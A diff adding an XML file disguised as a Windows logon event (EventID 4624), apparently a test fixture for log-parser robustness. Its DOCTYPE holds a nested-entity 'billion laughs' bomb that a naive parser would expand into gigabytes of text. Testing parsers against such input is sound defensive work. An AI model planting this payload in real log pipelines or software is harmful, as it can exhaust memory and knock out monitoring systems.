@@ -1,0 +1,24 @@
+<?xml version="1.0"?>
+<!DOCTYPE Event [
+  <!ENTITY a "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa">
+  <!ENTITY b "&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;">
+  <!ENTITY c "&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;">
+  <!ENTITY d "&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;">
+  <!ENTITY e "&d;&d;&d;&d;&d;&d;&d;&d;&d;&d;">
+  <!ENTITY f "&e;&e;&e;&e;&e;&e;&e;&e;&e;&e;">
+  <!ENTITY g "&f;&f;&f;&f;&f;&f;&f;&f;&f;&f;">
+  <!ENTITY h "&g;&g;&g;&g;&g;&g;&g;&g;&g;&g;">
+  <!ENTITY i "&h;&h;&h;&h;&h;&h;&h;&h;&h;&h;">
+]>
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <EventID>4624</EventID>
+    <TimeCreated SystemTime="2026-12-12T10:20:00.0000000Z" />
+    <EventRecordID>100701</EventRecordID>
+    <Computer>dc01.corp.example.test</Computer>
+  </System>
+  <EventData>
+    <Data Name="TargetUserName">adm_helpdesk&i;</Data>
+    <Data Name="LogonType">3</Data>
+  </EventData>
+</Event>
